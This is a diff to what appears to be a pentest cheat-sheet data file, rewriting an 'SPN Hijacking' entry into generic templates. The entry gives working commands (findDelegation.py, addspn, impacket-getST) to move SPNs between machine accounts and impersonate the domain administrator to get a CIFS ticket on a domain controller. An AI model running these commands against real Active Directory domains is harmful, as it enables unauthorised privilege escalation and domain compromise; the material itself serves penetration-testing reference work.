@@ -761,7 +761,7 @@ swaks --to RECIEVER@example.com --from SENDER@example.com -ap --attach @config.L
             },
             {
                 "title": "SPN Hijacking",
-                "explanation": "Hijack ",
+                "explanation": "Hijack SPNs to impersonate a privileged user and obtain a service ticket for a high-value target in the domain.",
                 "language": bash,
                 "command": "SPN hijacking",
                 "command_variation": `##### REQUIREMENTS:
@@ -782,22 +782,20 @@ swaks --to RECIEVER@example.com --from SENDER@example.com -ap --attach @config.L
 # 1. show SPNs listed in the KCD configuration
 findDelegation.py "{{DOMAIN}}.{{ROOTDNS}}"/"{{USERNAME}}":'{{PASSWORD}}'
 
-# 2. view the SPN's of web01$ and dc01$
-addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'web01\$' -q '{{RHOST}}'
-addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'dc01\$' -q '{{RHOST}}'
+# 2. view the SPN's of machine_account_1$ and machine_account_2$
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'machine_account_1\$' -q '{{RHOST}}'
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'machine_account_2\$' -q '{{RHOST}}'
 
-# 3. remove the 'HTTP/WEB01.pirate.htb' SPN and 'HTTP/WEB01' from web01$
-addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'web01\$' -s 'REMOVE/SPN.{{DOMAIN}}.{{ROOTDNS}}' -r {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
-addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'web01\$' -s 'REMOVE/SPN.{{DOMAIN}}.{{ROOTDNS}}' -r {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
+# 3. remove specific SPNs from machine_account_1$ (-r option)
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'machine_account_1\$' -s 'REMOVE/SPN.{{DOMAIN}}.{{ROOTDNS}}' -r {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'machine_account_1\$' -s 'REMOVE/SPN.{{DOMAIN}}.{{ROOTDNS}}' -r {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
 
-### hier verder + aanpassen van commentaar boven commando's
-
-# 4. add the 'HTTP/WEB01.pirate.htb' SPN and 'HTTP/WEB01' to dc01$
-addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'dc01\$' -s 'HTTP/WEB01.pirate.htb' dc01.pirate.htb
-addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'dc01\$' -s 'HTTP/WEB01' dc01.pirate.htb
+# 4. add the removed SPNs from step 3 to machine_account_2$
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'machine_account_2\$' -s 'ADD/SPN.{{DOMAIN}}.{{ROOTDNS}}' {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'machine_account_2\$' -s 'ADD/SPN.{{DOMAIN}}.{{ROOTDNS}}' {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
 
 # 5. request a service ticket, as the administrator user, since the user a.white_adm has delegationrights to the 'HTTP/WEB01.pirate.htb' and 'HTTP/WEB01' SPN
-impacket-getST -spn 'HTTP/WEB01.{{DOMAIN}}.htb' -impersonate "administrator" '{{DOMAIN}}'/'{{USERNAME}}':'{{PASSWORD}}' -altservice 'CIFS/DC01.{{DOMAIN}}.htb' -dc-ip 10.129.17.89
+impacket-getST -spn '<PROTO>/{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}' -impersonate "administrator" '{{DOMAIN}}'/'{{USERNAME}}':'{{PASSWORD}}' -altservice 'CIFS/{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}' -dc-ip {{RHOST}}
 
 ### --- EXAMPLE SCENARIO --- ###
 # 1. show SPNs listed in the KCD configuration
